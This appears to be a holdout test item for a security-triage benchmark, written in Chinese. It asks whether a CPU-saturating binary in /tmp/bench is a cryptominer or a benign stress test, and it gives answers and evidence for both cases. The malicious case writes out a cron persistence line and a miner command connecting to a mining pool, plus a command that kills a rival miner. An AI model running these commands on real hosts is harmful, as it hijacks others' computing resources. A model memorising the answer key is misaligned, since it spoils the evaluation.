@@ -1,0 +1,38 @@
+title: 占满处理器的程序
+asks: 压测和挖矿都会占满处理器，要看参数、连到哪里、会不会自己停
+attack: [T1496, T1053.003]
+split: holdout
+host: upf-test-02
+clock: 2026-11-18 21:30
+target: {path: /tmp/bench/worker, type: elf}
+cases:
+  a:
+    title: 连接矿池，停了还会被拉起来
+    answer: malicious
+    why: 运行参数里是矿池地址和钱包名，业务账号的定时任务每十分钟检查一次，没在跑就重新拉起，还会杀掉别的挖矿程序。
+    trap: 目录和文件名看着像压测。
+    key:
+      - {fact: 参数里是矿池地址, text: ['203.0.113.50']}
+      - {fact: 定时任务反复拉起, text: ['*/10']}
+    facts:
+      - {at: 0s, file: /tmp/bench/worker, did: create, sha: target}
+      - {at: 30s, file: /var/spool/cron/upfapp, did: create}
+      - {at: 15m, content: /var/spool/cron/upfapp, text: '*/10 * * * * pgrep -f bench/worker || /tmp/bench/worker -o stratum+tcp://203.0.113.50:3333 -u w1 -t 32'}
+      - {at: 40s, run: 'pkill -f kdevtmpfsi', as: upfapp}
+      - {at: 10m, run: '/usr/sbin/crond -n', as: root, id: cron}
+      - {at: 10m, run: '/tmp/bench/worker -o stratum+tcp://203.0.113.50:3333 -u w1 -t 32', as: upfapp, id: w, by: cron}
+      - {at: 10m, connect: '203.0.113.50:3333', by: w}
+  b:
+    title: 测试机上的性能压测
+    answer: benign
+    why: 测试人员在测试机上现场编译并运行，限定跑十分钟，参数和结果文件都是吞吐量，没有设自启动。
+    key:
+      - {fact: 限时运行并输出测试结果, text: ['result.json']}
+      - {fact: 结果是吞吐量数据, text: ['throughput_mpps']}
+    facts:
+      - {at: -5m, login: perf-test, from: 10.20.4.5, how: 公钥, result: success}
+      - {at: 0s, run: 'gcc -O2 -pthread -o /tmp/bench/worker /tmp/bench/worker.c', as: perf-test, id: gcc}
+      - {at: 1s, file: /tmp/bench/worker, did: create, by: gcc, sha: target}
+      - {at: 30s, run: '/tmp/bench/worker -t 32 -d 600 --report /tmp/bench/result.json', as: perf-test, id: w}
+      - {at: 11m, file: /tmp/bench/result.json, did: create, by: w}
+      - {at: 15m, content: /tmp/bench/result.json, text: '{"threads": 32, "seconds": 600, "throughput_mpps": 18.4, "drops": 0}'}
